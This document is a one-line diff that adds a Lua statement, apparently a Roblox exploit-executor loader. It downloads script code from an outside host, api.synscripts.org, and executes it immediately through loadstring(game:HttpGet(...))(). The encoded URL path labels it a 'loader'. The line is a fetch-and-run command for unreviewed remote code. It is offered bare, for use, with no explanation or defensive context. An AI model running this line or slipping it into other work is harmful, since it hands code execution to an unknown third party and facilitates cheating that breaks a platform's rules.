@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.synscripts.org/run/eyJpZCI6Ijc5MGU5MTZkLWZjOGItNDEzYS05NjYwLWQ3ZDA4ZjlhYWM0OSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0="))()
